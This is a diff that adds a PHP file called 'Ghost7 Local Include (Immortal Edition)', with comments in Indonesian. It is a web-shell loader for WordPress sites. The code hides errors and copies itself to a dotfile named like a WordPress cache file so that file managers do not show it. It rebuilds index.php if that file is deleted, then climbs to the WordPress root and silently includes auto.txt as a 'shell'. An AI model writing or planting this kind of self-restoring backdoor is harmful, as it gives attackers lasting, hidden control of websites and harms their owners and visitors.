@@ -1,0 +1,61 @@
+<?php
+/**
+ * Ghost7 Local Include (Immortal Edition)
+ * 100% Anti-Blank | No Internet | Self-Healing Anti-Delete
+ */
+error_reporting(0);
+@ini_set('display_errors', 0);
+set_time_limit(0);
+
+// ==========================================
+// 1. ANTI-DELETE ENGINE (Self-Cloning)
+// ==========================================
+$self_file = __FILE__;
+$self_code = @file_get_contents($self_file);
+
+// Nama file backup disamarkan (seolah-olah file cache WP)
+// Kita pake titik di depan biar ga keliatan di File Manager biasa
+$backup_name = '.wp-cache-' . md5('ghost7_local_bak') . '.php';
+$backup_path = dirname($self_file) . '/' . $backup_name;
+
+if ($self_code) {
+    // Bikin backup kalau belum ada
+    if (!file_exists($backup_path)) {
+        @file_put_contents($backup_path, $self_code);
+    }
+    
+    // KALAU LU AKSES FILE BACKUP, DIA BAKAL BIKIN ULANG FILE UTAMA
+    // (Asumsi nama file utamanya adalah index.php atau c.php)
+    if (basename($self_file) !== 'index.php') {
+        $main_file = dirname($self_file) . '/index.php';
+        if (!file_exists($main_file)) {
+            @file_put_contents($main_file, $self_code);
+        }
+    }
+}
+
+// ==========================================
+// 2. EXECUTION (Local Include)
+// ==========================================
+$local_file = dirname(__FILE__) . '/auto.txt';
+
+if (!file_exists($local_file)) {
+    die("File auto.txt tidak ada di folder ini.");
+}
+
+// Pindah ke root WordPress (Biar Auto Login & wp-load.php Ketemu)
+$wp_root = dirname(__FILE__);
+for($i=0; $i<10; $i++){
+    if(file_exists($wp_root . "/wp-load.php")) break;
+    $wp_root = dirname($wp_root);
+}
+@chdir($wp_root);
+
+// Eksekusi Shell
+try {
+    // Pake include biar stabil
+    include($local_file);
+} catch (Throwable $e) {
+    // Silent fail
+}
+?>
